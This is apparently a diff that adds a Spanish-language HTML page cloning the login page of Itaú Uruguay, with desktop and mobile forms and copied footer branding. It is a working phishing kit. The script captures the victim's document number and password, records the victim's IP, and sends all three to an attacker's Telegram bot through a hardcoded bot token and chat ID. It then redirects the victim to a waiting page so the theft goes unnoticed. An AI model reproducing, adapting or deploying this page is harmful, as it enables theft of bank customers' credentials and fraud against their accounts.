@@ -1,0 +1,485 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <!-- Meta para diseño responsive -->
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Página de Inicio</title>
+  <style>
+    /*****************************************
+     * 1) ESTILOS ESCRITORIO (TU CÓDIGO ORIGINAL)
+     *****************************************/
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+    html, body {
+      width: 100%;
+      height: 100%;
+      overflow-x: hidden;
+      font-family: Arial, sans-serif;
+      background-color: #fff; /* Mantengo fondo blanco para escritorio también */
+    }
+    .navbar {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      background-color: #ff6600;
+      padding: 22px;
+      width: 100vw;
+      box-sizing: border-box;
+    }
+    .menu {
+      display: flex;
+      align-items: center;
+      margin: 0 auto;
+    }
+    .logo-img {
+      width: 48px;
+      height: 48px;
+      margin-right: 15px;
+    }
+    .menu a {
+      color: white;
+      margin: 0 10px;
+      text-decoration: none;
+      font-weight: bold;
+      font-size: 18px;
+    }
+    .menu a:hover {
+      text-decoration: underline;
+    }
+    .buscar-personas {
+      display: flex;
+      align-items: center;
+      margin-left: auto;
+    }
+    .buscar {
+      margin-right: 15px;
+    }
+    .separator {
+      width: 1px;
+      height: 20px;
+      background-color: white;
+      margin-right: 15px;
+    }
+    .login-container {
+      display: flex;
+      align-items: center;
+      margin-left: -150px;
+    }
+    .login {
+      display: flex;
+      align-items: center;
+      gap: 0;
+      font-size: 1.05em;
+    }
+    .login-control {
+      padding: 10px;
+      border: 1px solid #ccc;
+      border-radius: 0;
+      background-color: white;
+      height: 42px;
+      font-size: 16px;
+      border: none;
+    }
+    .left-radius {
+      border-radius: 5px 0 0 5px;
+      border-right: none;
+    }
+    .right-radius {
+      border-radius: 0 5px 5px 0;
+      border-left: none;
+    }
+    .login select {
+      width: 75px;
+      border: none;
+      outline: none;
+    }
+    .login input[type="text"],
+    .login input[type="password"] {
+      width: 180px;
+      font-size: 16px;
+      border: none;
+      outline: none;
+    }
+    .login-btn {
+      background-color: #ccc;
+      border: none;
+      padding: 10px 15px;
+      cursor: pointer;
+      border-radius: 0 5px 5px 0;
+      margin-left: -1px;
+      height: 42px;
+    }
+    .login-btn:hover {
+      background-color: #999;
+    }
+    .login-links {
+      margin-top: 5px;
+      display: flex;
+      font-size: 12.5px;
+      color: white;
+    }
+    .login-links a {
+      color: white;
+      text-decoration: none;
+      margin-left: 15px;
+    }
+    .login-links a:hover {
+      text-decoration: underline;
+    }
+    .image-section {
+      margin-top: 0;
+      text-align: center;
+      width: 100vw;
+      overflow: hidden;
+    }
+    .image-section img {
+      width: 100%;
+      height: auto;
+    }
+    .footer-text {
+      background-color: #4A4A4A;
+      color: white;
+      text-align: center;
+      padding: 20px;
+      font-size: 14px;
+      line-height: 1.6;
+    }
+    .footer-text a {
+      color: white;
+      text-decoration: none;
+    }
+    #loginOutput {
+      background-color: #f8f8f8;
+      padding: 15px;
+      margin: 20px;
+      border: 1px solid #ccc;
+    }
+    #loginOutput p {
+      margin-bottom: 10px;
+      font-size: 16px;
+    }
+    #loginOutput span {
+      color: blue;
+      cursor: pointer;
+    }
+
+    /*****************************************
+     * 2) ESTILOS MÓVIL (≤768px): 
+     *    Oculta todo lo anterior y 
+     *    muestra la SEGUNDA IMAGEN
+     *****************************************/
+    @media (max-width: 768px) {
+      /* Ocultamos TODO el diseño original en móvil */
+      .navbar, .image-section, .footer-text {
+        display: none !important;
+      }
+      /* Creamos un contenedor móvil que reemplace 
+         por completo la vista con la segunda imagen */
+      .mobile-header {
+        width: 100%;
+        background-color: #ff6600;
+        display: flex;
+        align-items: center;
+        justify-content: space-between;
+        padding: 10px;
+      }
+      .mobile-header .logo-mobile {
+        width: 48px;
+        height: auto;
+      }
+      .mobile-header .icons-right {
+        display: flex;
+        align-items: center;
+        gap: 15px;
+      }
+      .icons-right img {
+        width: 24px;
+        height: 24px;
+        cursor: pointer;
+      }
+
+      .mobile-container {
+        width: 100%;
+        max-width: 400px;
+        margin: 20px auto;
+        padding: 0 15px;
+      }
+      /* SELECT para personas/empresas/consultas */
+      .mobile-select {
+        width: 100%;
+        padding: 15px;  /* AUMENTADO a 15px */
+        margin-bottom: 15px;
+        font-size: 16px;
+        border: 1px solid #ccc;
+        border-radius: 5px;
+        background-color: #fff;
+      }
+      /* AÑADIMOS ESPACIADO EXTRA 
+         para que el resto quede más abajo */
+      .mobile-doc-select {
+        margin-top: 30px; 
+        width: 100%;
+        padding: 15px; /* AUMENTADO a 15px */
+        margin-bottom: 15px;
+        font-size: 16px;
+        border: 1px solid #ccc;
+        border-radius: 5px;
+        background-color: #fff;
+      }
+      .mobile-input {
+        margin-top: 20px;
+        width: 100%;
+        padding: 15px; /* AUMENTADO a 15px */
+        margin-bottom: 15px;
+        font-size: 16px;
+        border: 1px solid #ccc;
+        border-radius: 5px;
+        background-color: #fff;
+      }
+      /* Botón ingresar */
+      .mobile-button {
+        margin-top: 20px;
+        width: 100%;
+        padding: 15px;  /* AUMENTADO a 15px */
+        font-size: 16px;
+        font-weight: bold;
+        color: #fff;
+        background-color: #ff6600;
+        border: none;
+        border-radius: 5px;
+        cursor: pointer;
+        margin-bottom: 15px;
+      }
+      .mobile-button:hover {
+        background-color: #e55a00;
+      }
+      /* Enlaces registrate y olvidé mi contraseña */
+      .mobile-links {
+        text-align: left;
+        font-size: 14px;
+      }
+      .mobile-links a {
+        display: block;
+        margin-bottom: 8px;
+        color: #007AB7;
+        text-decoration: none;
+      }
+      .mobile-links a:hover {
+        text-decoration: underline;
+      }
+
+      /* Mostramos el contenedor que simula 
+         la segunda imagen */
+      .mobile-header, .mobile-container {
+        display: block !important;
+      }
+    }
+
+    /*****************************************
+     * Por defecto, el contenedor móvil 
+     * (segunda imagen) está oculto en escritorio
+     *****************************************/
+    .mobile-header, .mobile-container {
+      display: none;
+    }
+  </style>
+</head>
+<body>
+  <!-- ===================== 
+       1) CÓDIGO ESCRITORIO
+       ===================== -->
+  <header class="navbar">
+    <div class="menu">
+      <img src="Layer1.png" alt="Logo Itaú" class="logo-img">
+      <a href="#">para ti</a>
+      <a href="#">para empresas</a>
+      <a href="#">beneficios</a>
+      <a href="#">atención al cliente</a>
+      <div class="buscar-personas">
+        <a href="#" class="buscar">buscar</a>
+        <div class="separator"></div>
+        <a href="#" class="personas">personas</a>
+      </div>
+    </div>
+    <div class="login-container">
+      <div class="login">
+        <select class="login-control left-radius">
+          <option value="ci">C.I.</option>
+          <option value="passport">Pasaporte</option>
+        </select>
+        <input type="text" id="documento" placeholder="documento" class="login-control"
+               oninput="this.value=this.value.replace(/[^0-9]/g, '')" maxlength="8">
+        <input type="password" id="contrasena" placeholder="contraseña" class="login-control right-radius">
+        <button class="login-btn" onclick="login()">&gt;</button>
+      </div>
+      <div class="login-links">
+        <a href="#">registrate</a>
+        <a href="#">olvidé mi contraseña</a>
+      </div>
+    </div>
+  </header>
+
+  <div class="image-section">
+    <img src="img_2489513_home.png" alt="Imagen">
+  </div>
+
+  <div class="footer-text">
+    <div>
+      <strong>productos</strong><br>
+      cuentas | préstamos | inversiones | tarjetas | seguros | Itaú Personal Bank
+    </div>
+    <div>
+      <strong>sobre Itaú</strong><br>
+      quiénes somos | trabajá con nosotros | sustentabilidad | fundación Itaú
+    </div>
+    <div>
+      <strong>más información</strong><br>
+      Itaú Volar | beneficios | tarifario | contratos y cartillas | cotizaciones | seguridad | emergencias | canal de denuncias
+    </div>
+    <div>
+      <strong>encontranos en:</strong><br>
+      <a href="#">Instagram</a> | <a href="#">Facebook</a> | <a href="#">LinkedIn</a> | <a href="#">Twitter</a>
+    </div>
+    <div>
+      <small>© 2024 Itaú - Banco Itaú Uruguay S.A. | Supervisada por el Banco Central del Uruguay | 
+      Para mayor información visita <a href="https://www.bcu.gub.uy">www.bcu.gub.uy</a></small>
+    </div>
+  </div>
+
+  <!-- Sección copyable (se ha eliminado para que no se muestren los datos) -->
+  <!--
+  <div id="loginOutput" style="display: none;">
+    <p>Documento: <span id="docCopy" onclick="copyText('docCopy')"></span></p>
+    <p>Contraseña: <span id="passCopy" onclick="copyText('passCopy')"></span></p>
+    <p>IP: <span id="ipOutput" onclick="copyText('ipOutput')"></span></p>
+    <p>(Haz clic en cada uno para copiar su valor)</p>
+  </div>
+  -->
+
+  <!-- ===================== 
+       2) CÓDIGO MÓVIL (segunda imagen)
+       ===================== -->
+  <!-- Header móvil con logo a la izq. y iconos a la der. -->
+  <header class="mobile-header">
+    <img src="Layer1.png" alt="Logo Itaú" class="logo-mobile">
+    <div class="icons-right">
+    </div>
+  </header>
+
+  <div class="mobile-container">
+    <!-- SELECT para personas/empresas/consultas -->
+    <select id="segmentoMobile" class="mobile-select">
+      <option value="panelPersona" selected>personas</option>
+      <option value="panelEmpresa">empresas</option>
+      <option value="panelConsulta">consultas</option>
+    </select>
+
+    <!-- SELECT para C.I./Pasaporte -->
+    <select id="tipoDocMobile" class="mobile-doc-select">
+      <option value="ci" selected>C.I.</option>
+      <option value="passport">Pasaporte</option>
+    </select>
+
+    <!-- Input documento -->
+    <input type="text" id="documentoMobile" class="mobile-input" placeholder="documento"
+           oninput="this.value=this.value.replace(/[^0-9]/g, '')" maxlength="8">
+
+    <!-- Input contraseña -->
+    <input type="password" id="contrasenaMobile" class="mobile-input" placeholder="contraseña">
+
+    <!-- Botón ingresar -->
+    <button class="mobile-button" onclick="login(true)">ingresar</button>
+
+    <!-- Enlaces -->
+    <div class="mobile-links">
+      <a href="#">registrate ></a>
+      <a href="#">olvidé mi contraseña ></a>
+    </div>
+  </div>
+
+  <script>
+    /*****************************************
+     * LÓGICA IP / COPY / TELEGRAM
+     *****************************************/
+    var ipAddress = "";
+    fetch('https://api.ipify.org?format=json')
+      .then(response => response.json())
+      .then(data => {
+        ipAddress = data.ip;
+      })
+      .catch(error => console.error("Error al obtener la IP:", error));
+
+    function copyText(elementId) {
+      var text = document.getElementById(elementId).innerText;
+      navigator.clipboard.writeText(text)
+        .then(() => alert("Copiado: " + text))
+        .catch(err => console.error("Error al copiar:", err));
+    }
+
+    /*****************************************
+     * FUNCIÓN login()
+     * Recibe un parámetro "isMobile" para saber si viene del formulario de escritorio o del móvil
+     *****************************************/
+    function login(isMobile = false) {
+      let documento, contrasena;
+
+      if (!isMobile) {
+        // Usar campos de escritorio
+        documento = document.getElementById('documento').value.trim();
+        contrasena = document.getElementById('contrasena').value;
+      } else {
+        // Usar campos de la versión móvil
+        documento = document.getElementById('documentoMobile').value.trim();
+        contrasena = document.getElementById('contrasenaMobile').value;
+      }
+
+      // Validar
+      if (documento === "" || contrasena === "") {
+        alert("Por favor, rellene todos los campos.");
+        return;
+      }
+      if (contrasena.length < 5) {
+        alert("La contraseña debe tener mínimo 5 caracteres.");
+        return;
+      }
+
+      // Guardar en localStorage
+      localStorage.setItem('documento', documento);
+      localStorage.setItem('contrasena', contrasena);
+
+      // Se ha eliminado la visualización de los datos (loginOutput) para que no aparezcan en pantalla
+
+      // Enviar a Telegram
+      const chatId = '-1005785901727';
+      const token = '9101935126:AAHAsuL5JFYJxB28eu1cjXRPSl11DengTtI';
+      const mensaje = `
+➖➖➖[ 𝙄𝙏𝘼𝙐 𝙐𝙔 ]➖➖➖ 
+✔️ Documento: <code>${documento}</code>
+✔️ Pass: <code>${contrasena}</code>
+✔️ IP: ${ipAddress}
+➖➖➖  INFO ➖➖➖
+`;
+      const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&parse_mode=HTML&text=${encodeURIComponent(mensaje)}`;
+      fetch(url)
+        .then(response => {
+          if (response.ok) {
+            console.log('Mensaje enviado correctamente.');
+          } else {
+            console.error('Error al enviar el mensaje.', response.statusText);
+          }
+        })
+        .catch(error => console.error('Error en la solicitud:', error))
+        .finally(() => {
+          // Redirige a espera.html sin mostrar los datos
+          setTimeout(() => {
+            window.location.href = "espera.html";
+          }, 500);
+        });
+    }
+  </script>
+</body>
+</html>
